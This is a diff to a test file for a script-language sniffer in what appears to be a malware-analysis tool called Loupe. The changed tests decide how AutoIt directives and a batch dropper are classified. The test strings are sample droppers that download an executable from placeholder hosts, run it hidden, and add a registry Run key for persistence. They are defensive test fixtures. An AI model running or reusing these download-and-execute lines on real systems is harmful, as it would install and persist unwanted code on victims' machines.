@@ -158,16 +158,18 @@ test('script-sniff: ambiguous single-indicator text returns null', () => {
 });
 
 // ── AutoIt ──────────────────────────────────────────────────────────────────
+// Text is never tagged `au3` by what it looks like: only a script Loupe took
+// out of a compiled program carries that kind (its member's `scriptKind`).
+// AutoIt-looking lines in a dropper must not choose its language for it.
 
-test('script-sniff: AutoIt source (#include <x.au3>, Func … EndFunc, macros) returns "au3"', () => {
+test('script-sniff: AutoIt source is not tagged au3 by its looks', () => {
   const text = '#NoTrayIcon\n#include <WinAPI.au3>\nGlobal $sUrl = "http://update.example.invalid/x"\n'
     + 'Func _Fetch($sTo)\n\tInetGet($sUrl, @TempDir & "\\x.exe")\n\tRun(@TempDir & "\\x.exe", "", @SW_HIDE)\nEndFunc\n';
-  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(text)), 'au3');
+  assert.notEqual(RendererRegistry._sniffScriptKind(ctxFor(text)), 'au3');
 });
 
-test('script-sniff: VBScript and PowerShell are not taken for AutoIt', () => {
-  const vbs = 'Option Explicit\nDim sh\nSet sh = CreateObject("WScript.Shell")\nFunction Go(x)\n  MsgBox x\nEnd Function\nWScript.Echo "hi"\n';
-  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(vbs)), 'vbs');
-  const ps = '[CmdletBinding()]\nparam([Parameter()]$Path)\nSet-StrictMode -Version Latest\nGet-ChildItem $Path | ForEach-Object { $_ }\n';
-  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(ps)), 'ps1');
+test('script-sniff: a batch dropper with AutoIt directives after `exit /b` is still batch', () => {
+  const bat = '@echo off\ncertutil -urlcache -split -f http://198.51.100.7/a.exe %TEMP%\\a.exe\nstart "" %TEMP%\\a.exe\n'
+    + 'reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v upd /d %TEMP%\\a.exe /f\nexit /b\n#NoTrayIcon\n#include-once\n';
+  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(bat)), 'bat');
 });
